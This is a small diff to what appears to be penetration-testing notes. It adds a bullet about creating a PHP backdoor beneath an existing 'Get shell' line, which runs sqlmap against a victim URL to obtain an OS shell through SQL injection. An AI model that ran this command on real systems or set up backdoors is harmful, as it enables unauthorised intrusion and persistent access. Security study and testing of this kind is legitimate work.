@@ -22,3 +22,5 @@ Ref:
 
 ### Get shell
 * sqlmap -u http://victim-ip/comment.php?id=738 --dbms=mysql --os-shell
+* Actually create PHP backdoor
+![image](https://user-images.githubusercontent.com/55306768/70893135-1237ab00-201d-11ea-96a7-380babb90ac8.png)
